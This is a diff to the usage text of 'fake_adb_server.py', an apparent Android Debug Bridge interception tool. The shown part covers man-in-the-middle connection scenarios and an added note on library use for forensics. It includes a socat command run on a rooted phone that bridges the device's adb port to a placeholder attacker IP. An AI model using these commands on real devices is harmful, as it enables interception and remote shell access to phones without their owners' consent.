@@ -42,18 +42,18 @@ Modes
 Connection scenarios
 ────────────────────
   A. Transparent MITM (adb client → us → real device):
-       python3 fake_adb_server.py --bind 127.0.0.1 --port 5037 \\
+       python3 fake_adb_server.py --bind 0.0.0.0 --port 5037 \\
                                   --device-ip <phone_ip> --device-port 5555
        adb -H 127.0.0.1 -P 5037 shell id
 
   B. Device connects to us via root socat bridge on device:
-       # On device (root required):
+       # On device (root and terminal emulator required):
        socat TCP:<attacker_ip>:5037 TCP:127.0.0.1:5555
        # Attacker:
-       python3 fake_adb_server.py --bind 0.0.0.0 --port 5037
+       python3 fake_adb_server.py --bind 192.168.1.x --port 5037
 
   C. Standard adb connect to our stub (standalone):
-       python3 fake_adb_server.py --bind 0.0.0.0 --port 5555
+       python3 fake_adb_server.py --bind 192.168.1.x --port 5555
        adb connect <attacker_ip>:5555
 
 Usage
@@ -64,6 +64,12 @@ Usage
                                  [--log-dir ./captures] [-v]
 
   As library:
+      For integrating this utility into a custom stack
+      for running forensics and more targetting Android 
+      devices this script can be imported as a library.
+
+      Below is an implementation example:
+      
       from fake_adb_server import FakeADBServer, ServerConfig
       from pathlib import Path
       import threading
